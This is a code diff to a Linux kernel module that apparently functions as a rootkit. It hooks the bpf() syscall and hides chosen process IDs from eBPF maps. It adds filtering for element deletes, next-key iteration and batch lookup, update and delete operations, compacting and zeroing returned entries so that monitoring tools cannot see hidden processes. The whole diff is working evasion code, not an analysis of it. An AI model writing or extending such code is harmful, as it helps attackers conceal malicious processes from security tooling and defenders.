@@ -942,11 +942,186 @@ static notrace u32 hook_bpf_prog_run_fn(u64 *regs, const struct bpf_insn *insn)
 static asmlinkage long (*orig_bpf)(const struct pt_regs *);
 static asmlinkage long (*orig_bpf_ia32)(const struct pt_regs *);
 
+/* Resolved in bpf_hook_init(); comparing f_op avoids trusting private_data
+ * from an arbitrary file descriptor passed to bpf(). */
+static const struct file_operations *bpf_map_fops_p;
+
+static notrace bool nch_bpf_key_hidden(u64 key_ptr)
+{
+    u32 kv;
+
+    if (!key_ptr)
+        return false;
+    if (get_user(kv, (u32 __user *)(unsigned long)key_ptr))
+        return false;
+    return kv > 0 && kv < PID_MAX_VALUE &&
+           should_hide_any_pid_by_int((int)kv);
+}
+
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,6,0)
+static notrace bool nch_bpf_map_from_fd(u32 map_fd, struct bpf_map **map_out,
+                                        struct fd *fd_out)
+{
+    struct file *file;
+
+    *fd_out = fdget(map_fd);
+    file = NCH_FD_FILE(*fd_out);
+    if (!file || !bpf_map_fops_p || file->f_op != bpf_map_fops_p) {
+        fdput(*fd_out);
+        return false;
+    }
+    *map_out = file->private_data;
+    if (!*map_out) {
+        fdput(*fd_out);
+        return false;
+    }
+    return true;
+}
+
+/* Copy one batch entry leftwards in user memory without a large allocation.
+ * The chunk loop is safe for overlapping dst < src (compaction direction). */
+static notrace int nch_user_move(u64 dst, u64 src, size_t len)
+{
+    char tmp[64];
+
+    while (len) {
+        size_t n = len < sizeof(tmp) ? len : sizeof(tmp);
+
+        if (copy_from_user(tmp, (const void __user *)(unsigned long)src, n))
+            return -EFAULT;
+        if (copy_to_user((void __user *)(unsigned long)dst, tmp, n))
+            return -EFAULT;
+        src += n;
+        dst += n;
+        len -= n;
+    }
+    return 0;
+}
+
+static notrace void nch_zero_user(u64 ptr, size_t len)
+{
+    static const char zeros[64];
+
+    while (ptr && len) {
+        size_t n = len < sizeof(zeros) ? len : sizeof(zeros);
+
+        if (copy_to_user((void __user *)(unsigned long)ptr, zeros, n))
+            return;
+        ptr += n;
+        len -= n;
+    }
+}
+
+static notrace int nch_bpf_batch_compact(u64 keys, u64 values, u32 count,
+                                          u32 key_size, u32 value_size,
+                                          bool has_values, u32 *out_count)
+{
+    u32 i, w = 0;
+
+    if (!keys || !key_size || count > (1U << 20))
+        return -EINVAL;
+    if (has_values && (!values || !value_size))
+        return -EINVAL;
+    for (i = 0; i < count; i++) {
+        u64 kp = keys + (u64)i * key_size;
+
+        if (key_size >= sizeof(u32) && nch_bpf_key_hidden(kp))
+            continue;
+        if (w != i) {
+            if (nch_user_move(keys + (u64)w * key_size, kp, key_size))
+                return -EFAULT;
+            if (has_values &&
+                nch_user_move(values + (u64)w * value_size,
+                              values + (u64)i * value_size, value_size))
+                return -EFAULT;
+        }
+        w++;
+    }
+    *out_count = w;
+    return 0;
+}
+
+static notrace long nch_bpf_batch_dispatch(const struct pt_regs *regs,
+                                           int cmd,
+                                           union bpf_attr __user *uattr,
+                                           asmlinkage long (*orig_fn)(const struct pt_regs *))
+{
+    struct bpf_map *map = NULL;
+    struct fd mf;
+    u32 map_fd = 0, count = 0, ks = 0, vs = 0, w = 0;
+    u64 keys = 0, values = 0;
+    bool has_values, prefilter;
+    long rc;
+
+    if (get_user(map_fd, &uattr->batch.map_fd))
+        return orig_fn(regs);
+    if (!nch_bpf_map_from_fd(map_fd, &map, &mf))
+        return orig_fn(regs);
+    ks = map->key_size;
+    vs = map->value_size;
+    if (get_user(count, &uattr->batch.count) ||
+        get_user(keys, &uattr->batch.keys) ||
+        get_user(values, &uattr->batch.values)) {
+        fdput(mf);
+        return orig_fn(regs);
+    }
+
+    has_values = (cmd == BPF_MAP_LOOKUP_BATCH ||
+                  cmd == BPF_MAP_LOOKUP_AND_DELETE_BATCH ||
+                  cmd == BPF_MAP_UPDATE_BATCH);
+    prefilter = (cmd == BPF_MAP_UPDATE_BATCH ||
+                 cmd == BPF_MAP_DELETE_BATCH);
+
+    if (!prefilter) {
+        int crc;
+
+        fdput(mf);
+        rc = orig_fn(regs);
+        if (rc != 0)
+            return rc;
+        if (get_user(count, &uattr->batch.count) ||
+            get_user(keys, &uattr->batch.keys) ||
+            get_user(values, &uattr->batch.values))
+            return rc;
+        crc = nch_bpf_batch_compact(keys, values, count, ks, vs,
+                                    has_values, &w);
+        if (crc == 0) {
+            if (w != count) {
+                put_user(w, &uattr->batch.count);
+                /* Do not leave the hidden entries in the caller's tail
+                 * slots after compacting the visible ones down. */
+                nch_zero_user(keys + (u64)w * ks,
+                              (size_t)(count - w) * ks);
+                if (has_values)
+                    nch_zero_user(values + (u64)w * vs,
+                                  (size_t)(count - w) * vs);
+            }
+        } else {
+            /* A successful lookup already copied every entry to user
+             * memory; fail closed by hiding the whole returned batch. */
+            put_user(0, &uattr->batch.count);
+            nch_zero_user(keys, (size_t)count * ks);
+            if (has_values)
+                nch_zero_user(values, (size_t)count * vs);
+        }
+        return rc;
+    }
+
+    rc = nch_bpf_batch_compact(keys, values, count, ks, vs,
+                               has_values, &w);
+    fdput(mf);
+    if (rc)
+        return rc;
+    if (w != count && put_user(w, &uattr->batch.count))
+        return -EFAULT;
+    return orig_fn(regs);
+}
+#endif /* >= 5.6 */
+
 /* Shared raw-bpf syscall filter for x64 (cmd=di, attr=si) and ia32
  * (cmd=bx, attr=cx). Reads the first 4 bytes of the map key directly from
  * the user attribute so a hidden PID key cannot be stashed even when the
- * map key is u64 (low 32 bits on little-endian) and filters BTF idr walks.
- * No fd resolution: the raw syscall path is the bypass we are closing. */
+ * map key is u64 (low 32 bits on little-endian) and filters BTF idr walks. */
 static notrace long bpf_syscall_dispatch(const struct pt_regs *regs,
                                          int cmd,
                                          union bpf_attr __user *uattr,
@@ -957,16 +1132,57 @@ static notrace long bpf_syscall_dispatch(const struct pt_regs *regs,
 
     if (!orig_fn) return -ENOSYS;
 
-    if ((cmd == BPF_MAP_LOOKUP_ELEM || cmd == BPF_MAP_UPDATE_ELEM) && uattr) {
+    if ((cmd == BPF_MAP_LOOKUP_ELEM || cmd == BPF_MAP_UPDATE_ELEM ||
+         cmd == BPF_MAP_DELETE_ELEM ||
+         cmd == BPF_MAP_LOOKUP_AND_DELETE_ELEM) && uattr) {
         u64 key_ptr = 0;
-        u32 kv = 0;
-        int g1 = get_user(key_ptr, &uattr->key);
-        int g2 = g1 ? -1 : get_user(kv, (u32 __user *)(unsigned long)key_ptr);
-        bool hide = (!g1 && !g2 && kv > 0 && kv < PID_MAX_VALUE)
-                    ? should_hide_any_pid_by_int((int)kv) : false;
-        if (!g1 && key_ptr && !g2 && kv > 0 && kv < PID_MAX_VALUE && hide)
-            return cmd == BPF_MAP_LOOKUP_ELEM ? -ENOENT : 0;
+        bool lookup = (cmd == BPF_MAP_LOOKUP_ELEM ||
+                       cmd == BPF_MAP_LOOKUP_AND_DELETE_ELEM);
+
+        if (!get_user(key_ptr, &uattr->key) &&
+            nch_bpf_key_hidden(key_ptr))
+            return lookup ? -ENOENT : 0;
     }
+
+    if (cmd == BPF_MAP_GET_NEXT_KEY && uattr) {
+        u64 orig_key = 0, next_key = 0;
+        int iter;
+        bool skipped_hidden = false;
+
+        if (get_user(orig_key, &uattr->key))
+            return orig_fn(regs);
+        for (iter = 0; iter < 4096; iter++) {
+            rc = orig_fn(regs);
+            if (rc != 0)
+                break;
+            if (get_user(next_key, &uattr->next_key) || !next_key)
+                break;
+            if (!nch_bpf_key_hidden(next_key))
+                break;
+            skipped_hidden = true;
+            /* Hidden next key: continue the walk from it, but point the
+             * input key at the caller's next_key buffer so the original
+             * input buffer is never modified. */
+            if (put_user(next_key, &uattr->key)) {
+                rc = -ENOENT;
+                break;
+            }
+        }
+        if (iter == 4096)
+            rc = -ENOENT;
+        if (skipped_hidden && rc != 0 && next_key)
+            put_user(0U, (u32 __user *)(unsigned long)next_key);
+        put_user(orig_key, &uattr->key);
+        return rc;
+    }
+
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,6,0)
+    if (uattr && (cmd == BPF_MAP_LOOKUP_BATCH ||
+                  cmd == BPF_MAP_LOOKUP_AND_DELETE_BATCH ||
+                  cmd == BPF_MAP_UPDATE_BATCH ||
+                  cmd == BPF_MAP_DELETE_BATCH))
+        return nch_bpf_batch_dispatch(regs, cmd, uattr, orig_fn);
+#endif
 
     hidden = READ_ONCE(nch_hidden_btf_id);
     if (hidden) {
@@ -1065,6 +1281,11 @@ notrace int bpf_hook_init(void)
     fn_map_put    = (t_map_put)   resolve_sym("bpf_map_put");
     fn_rb_discard        = (t_rb_discard)        resolve_sym("bpf_ringbuf_discard");
     fn_rb_discard_dynptr = (t_rb_discard_dynptr) resolve_sym("bpf_ringbuf_discard_dynptr");
+    bpf_map_fops_p = (const struct file_operations *)resolve_sym("bpf_map_fops");
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,6,0)
+    if (!bpf_map_fops_p)
+        pr_err("nch: bpf_map_fops unresolved; batch map filtering unavailable\n");
+#endif
 
     find_config_map_va();
 #endif
